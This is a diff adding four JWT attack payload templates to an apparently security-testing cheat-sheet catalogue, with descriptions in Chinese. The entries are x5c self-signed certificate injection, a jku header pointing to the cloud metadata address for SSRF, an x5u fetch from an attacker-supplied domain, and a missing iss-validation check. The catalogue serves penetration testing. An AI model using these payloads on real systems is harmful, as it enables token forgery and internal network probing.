@@ -146,6 +146,69 @@
       "vars": [],
       "risk": "attack",
       "source": "OWASP WSTG"
+    },
+    {
+      "id": "jwt-x5c-self-signed",
+      "title": "x5c 自签名证书注入",
+      "category": "头部注入",
+      "code": "{\"alg\":\"RS256\",\"x5c\":[\"{{base64_cert}}\"]}",
+      "desc": "把自签证书放进 x5c，若服务端只用证书内公钥验签而不校验证书链，即可用自有私钥伪造。",
+      "tags": [
+        "jwt",
+        "x5c",
+        "bypass"
+      ],
+      "vars": [
+        "base64_cert"
+      ],
+      "risk": "attack",
+      "source": "PortSwigger"
+    },
+    {
+      "id": "jwt-jku-ssrf",
+      "title": "jku 指向内网地址",
+      "category": "头部注入",
+      "code": "{\"alg\":\"RS256\",\"jku\":\"http://169.254.169.254/latest/meta-data/\"}",
+      "desc": "服务端拉取 jku 时会发起请求，可用于 SSRF 探测；也可指向自有 JWKS 实现签名伪造。",
+      "tags": [
+        "jwt",
+        "jku",
+        "ssrf"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PortSwigger"
+    },
+    {
+      "id": "jwt-x5u-remote-cert",
+      "title": "x5u 远程证书拉取",
+      "category": "头部注入",
+      "code": "{\"alg\":\"RS256\",\"x5u\":\"http://{{domain}}/cert.pem\"}",
+      "desc": "x5u 让服务端从指定 URL 取证书，若未限制来源即可自带证书与私钥完成伪造。",
+      "tags": [
+        "jwt",
+        "x5u",
+        "bypass"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
+      "source": "PortSwigger"
+    },
+    {
+      "id": "jwt-iss-missing",
+      "title": "iss 校验缺失",
+      "category": "检测思路",
+      "code": "{\"iss\":\"https://example.com\",\"sub\":\"admin\"}",
+      "desc": "把签发者改成任意值仍被接受，说明服务端未校验 iss，可配合密钥伪造扩大影响。",
+      "tags": [
+        "jwt",
+        "claim"
+      ],
+      "vars": [],
+      "risk": "low",
+      "source": "OWASP WSTG"
     }
   ]
 }
